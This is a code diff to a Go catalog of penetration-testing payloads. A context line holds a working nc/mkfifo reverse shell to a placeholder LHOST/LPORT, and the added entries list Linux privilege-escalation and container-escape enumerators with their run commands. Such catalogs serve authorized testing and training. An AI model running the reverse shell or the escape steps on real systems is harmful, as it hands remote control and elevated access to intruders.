@@ -167,4 +167,18 @@ var linuxCatalog = []Tool{
 	payloadEntry("nc / mkfifo reverse shell", "post · shell",
 		"Fallback for boxes whose nc lacks -e and whose bash can't do /dev/tcp",
 		`rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc {LHOST} {LPORT} >/tmp/f`, lhostFlag, lportFlag),
+
+	// ── privesc · automated: more enumerators (HackTricks: Linux PE) ───────
+	payloadEntry("linux-smart-enumeration (lse.sh)", "privesc · automated",
+		"Tiered enumeration (-l 0/1/2): quieter and more readable than linpeas, surfaces the same wins with less noise",
+		`./lse.sh -l 1 -i`),
+	payloadEntry("unix-privesc-check", "privesc · automated",
+		"Classic shell auditor for file/dir perms, cron, SUID and config weaknesses — handy where you can't run the big scripts",
+		`./unix-privesc-check standard`),
+	payloadEntry("deepce (container escape)", "privesc · automated",
+		"Docker/container enumeration & escape helper — run inside a container to find the way back out to the host",
+		`./deepce.sh`),
+	payloadEntry("linux-exploit-suggester 2 (les2)", "privesc · automated",
+		"Perl rewrite of the kernel-exploit suggester; a useful second opinion to les.sh against the running kernel",
+		`./linux-exploit-suggester-2.pl`),
 }
